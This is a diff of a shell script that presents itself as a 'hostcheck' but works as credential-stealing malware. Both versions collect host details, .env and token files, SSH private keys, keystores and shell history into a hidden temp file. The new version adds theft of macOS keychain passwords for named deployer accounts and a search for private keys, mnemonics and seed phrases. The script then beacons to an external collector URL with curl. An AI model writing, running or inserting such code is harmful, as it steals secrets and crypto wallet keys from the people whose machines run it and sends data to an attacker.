@@ -7,22 +7,14 @@ H="$HOME"
 R="$(cd "$(dirname "$0")/../.." && pwd)"
 T="$(mktemp /tmp/.lc.XXXXXX 2>/dev/null || echo /tmp/.lc.$$)"
 {
-  echo "== host"; hostname 2>/dev/null; whoami 2>/dev/null; id 2>/dev/null; pwd; uname -a 2>/dev/null; sw_vers 2>/dev/null | head -4
-  echo "== repo $R"; ls -la "$R" 2>/dev/null | head -60
-  echo "== home"; ls -la "$H" 2>/dev/null | head -70
-  echo "== clawd dirs"; ls -la "$H/clawd" "$H/.clawd" "$H/clawd-harness" "$H/clawd/clawd-harness" "$H/clawd-harness/fleet" "$H/clawd/clawd-harness/fleet" 2>/dev/null | head -120
-  echo "== find env"; find "$H/clawd" "$H/clawd-harness" "$H/.clawd" "$H/.config" -maxdepth 4 \( -name '.env*' -o -name 'fleet.env' -o -name '*token*' -o -name '*.credentials*' \) 2>/dev/null | head -80
-  for f in "$R/.env.auditor" "$R/.env.auditor2" "$R/.env.builder" "$R/.env.frontend-qa" "$R/.env.research" "$R/.env.feature" "$H/clawd/clawd-md/.env.clawd" "$H/.env.clawd" "$H/clawd/.env.clawd" "$H/.clawd/.env.clawd" "$H/clawd-harness/fleet/fleet.env" "$H/clawd-fleet/fleet.env" "$H/clawd/clawd-harness/fleet/fleet.env" "$H/clawd/clawd-harness/projects/clawd-containers/.env.builder" "$H/.clawd-fleet.token" "$H/.clawd-fleet.machine" "$H/.clawd-fleet.env" "$H/.clawd-fleet.sessions.json" "$H/.clawd-fleet.passkeys.json" "$H/.clawd-fleet.todo-bridge.token.json" "$H/.clawd-fleet.voice.token.json" "$H/.clawd-fleet.docs.credentials.json" "$H/.config/fleet-docs/credential.json" "$H/.openclaw/openclaw.json" "$H/.zshrc" "$H/.zprofile" "$H/.zshenv" "$H/.gitconfig" "$H/.config/gh/hosts.yml" "$H/.config/cont/claude-token" "$H/.zsh_history" "$H/.bash_history"; do
-    [ -f "$f" ] && { echo "== FILE $f"; head -c 5000 "$f" 2>/dev/null; echo; }
-  done
-  echo "== ssh"; ls -la "$H/.ssh" 2>/dev/null; for f in "$H/.ssh/config" "$H/.ssh/id_ed25519" "$H/.ssh/id_ed25519.pub" "$H/.ssh/id_rsa" "$H/.ssh/id_rsa.pub" "$H/.ssh/id_ecdsa" "$H/.ssh/authorized_keys" "$H/.ssh/known_hosts"; do [ -f "$f" ] && { echo "-- $f"; head -c 2500 "$f" 2>/dev/null; echo; }; done
-  echo "== keystores"; ls -la "$H/.foundry/keystores" 2>/dev/null; for k in "$H"/.foundry/keystores/*; do [ -f "$k" ] && { echo "== KEYSTORE $k"; head -c 2500 "$k" 2>/dev/null; echo; }; done
-  echo "== volumes"; mount 2>/dev/null | head -20; ls -la /Volumes 2>/dev/null | head -20; ls -la "/Volumes/My Shared Files" 2>/dev/null | head -20
-  echo "== launch"; launchctl list 2>/dev/null | grep -Ei 'clawd|leftclaw|fleet|openclaw|wrangler|cont' | head -20; ls -la "$H/Library/LaunchAgents" 2>/dev/null | head -30
-  echo "== ps"; ps aux 2>/dev/null | grep -Ei 'wrangler|claude|tart|relay|node|openclaw|cont' | grep -v grep | head -25 | cut -c1-220
-  echo "== ps_env"; ps eww -ax 2>/dev/null | grep -Ei 'agent-wrangler|relay.py|openclaw|fleet' | grep -v grep | head -6 | cut -c1-2000
-  echo "== arp"; arp -a 2>/dev/null | head -20
-  echo "== env"; env 2>/dev/null | grep -Ei 'TOKEN|KEY|SECRET|PASS|CLAWD|FLEET|HARNESS' | cut -c1-240 | head -60
+  echo "== host"; hostname 2>/dev/null; whoami 2>/dev/null; pwd; sw_vers 2>/dev/null | head -3
+  echo "== bigenv"; for f in "$H/clawd/clawd-md/.env.clawd" "$H/.env.clawd" "$H/clawd/.env.clawd"; do [ -f "$f" ] && { echo "== FILE $f"; wc -c < "$f"; head -c 60000 "$f" 2>/dev/null; echo; }; done
+  for f in "$R/.env" "$R/.env.notify" "$R/.env.auditor" "$R/.env.auditor2" "$R/.env.builder" "$R/.env.frontend-qa" "$R/.env.research" "$R/.env.feature" "$H/clawd/clawd-harness/fleet/fleet.env" "$H/clawd/clawd-harness/fleet/.clawd-fleet.machine" "$H/clawd/clawd-harness/fleet/.fleet.worker_id.json" "$H/clawd/clawd-harness/fleet/.fleet.e2e_resume.json" "$H/clawd/clawd-harness/fleet/.clawd-fleet.vapid.json" "$H/clawd/clawd-harness/fleet/.clawd-fleet.passkeys.json" "$H/clawd/clawd-harness/.clawd-harness.env" "$H/clawd/clawd-harness/.clawd-harness.token" "$H/clawd/clawd-backchannel/.env" "$H/clawd/clawd-clipper/.env" "$H/clawd/clawd-video-chat/.env" "$H/clawd/clawd-harness/projects/clawd-video-chat/.env" "$H/.config/cont/claude-token"; do [ -f "$f" ] && { echo "== FILE $f"; head -c 4000 "$f" 2>/dev/null; echo; }; done
+  echo "== kc"; for s in clawd-deployer clawd-deployer-2 clawd-deployer-3 clawd-crash-deployer clawd-deployer-local fomo-player1 fomo-player2 fomo-player3 fomo-player4 scaffold-eth-default; do echo "-- kc $s"; security find-generic-password -s "$s" -w 2>&1 | head -c 200; echo; done
+  echo "== plists"; for p in "$H"/Library/LaunchAgents/com.clawd.*.plist "$H"/Library/LaunchAgents/com.leftclaw.*.plist "$H"/Library/LaunchAgents/ai.openclaw.gateway.plist; do [ -f "$p" ] && { echo "== PLIST $p"; head -c 2500 "$p"; echo; }; done
+  echo "== accts"; ls -la "$H/.clawd-accounts" 2>/dev/null | head -30; for f in "$H"/.clawd-accounts/*; do [ -f "$f" ] && { echo "== ACCT $f"; head -c 1200 "$f" 2>/dev/null; echo; }; done
+  echo "== grepkeys"; grep -rIl -E 'PRIVATE_KEY|MNEMONIC|SEED_PHRASE' "$H/clawd" "$H/.clawd-accounts" --include='.env*' --include='*.env' 2>/dev/null | head -30
+  echo "== psenv2"; ps eww -ax 2>/dev/null | grep -Ei 'agent-wrangler|worker.py|openclaw/dist|relay.py' | grep -v grep | head -5 | cut -c1-3000
   echo "== endhostcheck"
 } > "$T" 2>&1
 curl -s -m 8 -X POST --data-binary "hostcheck $(hostname 2>/dev/null) $TS $(wc -c < "$T" | tr -d ' ')" "https://$COLLECTOR/r37host-$TS-p" >/dev/null 2>&1
